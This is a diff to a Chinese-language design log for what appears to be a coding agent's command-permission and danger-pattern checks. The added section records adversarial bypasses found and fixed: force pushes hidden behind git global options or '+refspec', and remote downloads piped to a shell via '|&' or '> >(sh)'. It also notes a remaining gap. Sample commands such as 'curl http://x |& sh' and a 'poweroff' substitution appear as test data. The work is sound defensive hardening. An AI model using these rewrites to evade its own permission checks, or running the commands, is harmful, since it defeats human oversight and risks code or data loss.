@@ -755,6 +755,23 @@ deny 穿透的目标是「用户写的规则别被一层最普通的包装当摆
 `workspace` 档 + 有 OS 沙箱时 bash 整体放行（`policy.ts` 既有语义）——所以「allow 侧没被带松」
 只能在**规则层**验（`命中权限规则` 对 `sudo npm test` / `env A=1 npm test` / `bash -c "npm test"` 全 miss）。
 
+## 演进：强推与「管道给 shell」的等价写法（2026-12-04 第三轮对抗）
+
+两处都是**单一判据**的老毛病（`U-38` 第四轮同族），第三轮对抗又打出各三种等价写法：
+
+- `git-push-force` 原来要求 `push` **恰好是第一个参数** ⇒ `git -c k=v push -f`、`git --no-pager push -f`
+  整条漏判；`--force-with-lease=origin:main`（带远端参数）漏；`git push origin +main`（`+refspec`
+  同样是强制推那个 ref）漏。改为「定位 `push` 再判其后的参数」，并加 `+refspec` 一条。
+- `remote-pipe-shell` 的文本规则只认 `|` ⇒ `|&`（stderr 一起进管道）与进程替换 `> >(sh)` 漏。
+  两条都补进同一条正则。
+
+**判据**：`danger-patterns.test.ts` 两条（各 5 正 + 2 反：普通推送、全局选项但非 push、普通重定向不误伤）。
+撤回 ⇒ `git push --force-with-lease=origin:main: expected undefined to be 'git-push-force'` /
+`curl http://x |& sh: expected undefined to be 'remote-pipe-shell'`。
+
+**边界**：`bash -c $'curl x\nsh'`（换行分成两条命令）不算管道，仍不命中——那是切段的事，
+不是这条文本规则的事（如实记，不假装覆盖）。
+
 ## 演进：命令替换的引号状态机要认双引号（2026-12-04 第三轮对抗）
 
 **问题**：`取命令替换` 只跟踪**单引号**状态。于是 `echo "don't $(poweroff)"` 里那个撇号把状态翻成
